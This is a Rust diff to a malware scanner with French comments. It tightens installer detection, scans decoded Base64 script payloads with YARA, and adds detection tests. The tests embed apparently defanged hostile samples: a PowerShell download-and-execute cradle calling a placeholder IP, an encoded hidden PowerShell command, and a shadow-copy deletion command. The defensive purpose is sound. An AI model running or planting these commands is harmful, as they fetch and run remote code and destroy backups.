@@ -13,9 +13,11 @@ const INSTALLER_MARKERS: &[&[u8]] = &[
     b"Squirrel.Windows", b"electron-builder", b"Advanced Installer",
 ];
 
+/// Le NOM du fichier ne compte pas : il est choisi par celui qui le distribue, et appeler un
+/// malware « setup.exe » suffisait à lui faire gagner la décote réservée aux installeurs.
 fn looks_like_installer(raw: &[u8], file_name: &str) -> bool {
-    let n = file_name.to_ascii_lowercase();
-    if n.ends_with(".msi") || n.contains("setup") || n.contains("install") {
+    // MSI : conteneur OLE (D0 CF 11 E0) portant l'extension .msi.
+    if file_name.to_ascii_lowercase().ends_with(".msi") && raw.starts_with(&[0xD0, 0xCF, 0x11, 0xE0]) {
         return true;
     }
     let head = &raw[..raw.len().min(8 * 1024 * 1024)];
@@ -82,7 +84,21 @@ pub async fn scan_file(file_path: &str, settings: &AppSettings) -> Result<ScanRe
 
     // 5. YARA scan
     let yara = YaraEngine::new();
-    let yara_matches = yara.scan(&raw_bytes);
+    let mut yara_matches = yara.scan(&raw_bytes);
+    // Charges Base64 des scripts : les règles doivent aussi voir le texte décodé, sinon un
+    // contournement AMSI ou un téléchargement encodé reste invisible.
+    if script_info.as_ref().is_some_and(|i| i.obfuscation_detected) {
+        if let Ok(content) = std::str::from_utf8(&raw_bytes) {
+            for text in script_parser::hidden_text(content) {
+                for mut m in yara.scan(text.as_bytes()) {
+                    if !yara_matches.iter().any(|x| x.rule_name == m.rule_name) {
+                        m.matched_strings.insert(0, "dans une charge Base64 décodée".to_string());
+                        yara_matches.push(m);
+                    }
+                }
+            }
+        }
+    }
 
     // 6. ClamAV local database
     let clamav = {
@@ -277,5 +293,52 @@ mod tests_evaluation {
         let r = scan("eicar.com", &eicar).await;
         assert!(r.yara_matches.iter().any(|m| m.rule_name == "EICAR_Test_File"));
         assert_ne!(r.verdict, Verdict::Safe, "p = {}", r.assessment.malicious_probability);
+    }
+
+    // ── Audit 2026-12 : couches cachées, évasions, clarté du verdict ──────────────
+
+    fn b64_utf16(cmd: &str) -> String {
+        use base64::Engine;
+        let bytes: Vec<u8> = cmd.encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
+        base64::engine::general_purpose::STANDARD.encode(bytes)
+    }
+
+    #[tokio::test]
+    async fn commande_powershell_encodee_est_decodee_et_detectee() {
+        let clair = String::from_utf8(sample("I~EX (New-Object Net.Web~Client).Download~String('http://198.51.100.7/p.ps1')")).unwrap();
+        let r = scan("run.bat", format!("powershell -NoP -W Hidden -EncodedCommand {}\n", b64_utf16(&clair)).as_bytes()).await;
+        let s = r.script_info.as_ref().expect("script");
+        assert!(s.dangerous_calls.iter().any(|c| c == "IEX"), "{:?}", s.dangerous_calls);
+        assert!(r.ioc_list.iter().any(|i| i.value.starts_with("Commandes cachées dans du Base64")));
+        assert_ne!(r.verdict, Verdict::Safe, "p = {}", r.verdict_score);
+    }
+
+    #[tokio::test]
+    async fn chaine_powershell_entre_apostrophes_n_est_pas_un_commentaire() {
+        let r = scan("x.ps1", &sample("'I~EX (New-Object Net.Web~Client).Download~String(\"http://198.51.100.7/a\")' | powershell -\n")).await;
+        let iex = r.detections.iter().find(|d| d.value == "IEX").expect("IEX détecté");
+        assert!(!iex.factors.iter().any(|f| f.label.contains("commentaires")));
+    }
+
+    #[test]
+    fn appeler_un_fichier_setup_ne_donne_aucune_decote() {
+        assert!(!looks_like_installer(b"MZ\x90\x00 payload", "setup.exe"));
+        assert!(!looks_like_installer(b"MZ", "x.msi"), "un .msi qui n'est pas un conteneur OLE");
+    }
+
+    #[tokio::test]
+    async fn categorie_en_clair_pour_chaque_issue() {
+        let sain = scan("notes2.txt", b"Liste de courses : pain, lait.\n").await;
+        assert_eq!(sain.assessment.category, "sain");
+
+        let fp = scan("install2.ps1", b"$u='https://github.com/x/y/releases/download/v1/t.zip'\nInvoke-WebRequest -Uri $u -OutFile t.zip\nStart-Process t.exe\n").await;
+        assert_eq!(fp.verdict, Verdict::Safe, "p = {}", fp.verdict_score);
+        assert_eq!(fp.assessment.category, "faux_positif_probable");
+        assert_eq!(fp.assessment.label, "Faux positif probable");
+        assert!(fp.explanation.contains("Faux positif probable"));
+
+        let m = scan("m2.ps1", &sample("I~EX (New-Object Net.Web~Client).Download~String('http://198.51.100.7/p.ps1')\nvss~admin del~ete sha~dows /all /quiet\n")).await;
+        assert_eq!(m.assessment.category, "menace_probable");
+        assert!(m.assessment.evidence.contains("Déduction"));
     }
 }
